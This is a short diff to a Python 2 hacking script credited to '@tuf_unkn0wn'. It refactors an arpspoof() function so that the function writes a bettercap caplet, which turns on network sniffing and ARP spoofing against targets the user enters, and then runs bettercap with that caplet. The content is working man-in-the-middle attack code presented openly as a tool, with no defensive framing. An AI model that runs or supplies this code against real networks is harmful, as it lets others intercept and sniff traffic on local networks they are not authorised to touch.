@@ -1,4 +1,4 @@
-#!/usr/local/bin/python
+#!/usr/bin/env python2
 # coding: latin-1
 #if you use this code give me credit @tuf_unkn0wn
 #i do not give you permission to show / edit this script without my credit
@@ -40,9 +40,10 @@ banner3list = [red, blue, green, purple]
 def arpspoof():
 	print "\033[93mif using multiple targets heres an example:	134.143.1.3, 134.143.1.6\033[0m\n"
 	h = raw_input("\033[1mTarget/s:\033[0m ")
-	os.system('echo "net.sniff on\n" >> arp.cap')
-	os.system('echo "set arp.spoof.targets {0}\n" >> arp.cap'.format(h))
-	os.system('echo "arp.spoof on\n" >> arp.cap')
+	with open('arp.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set arp.spoof.targets {0}\n'.format(h))
+		f.write('arp.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet arp.cap")
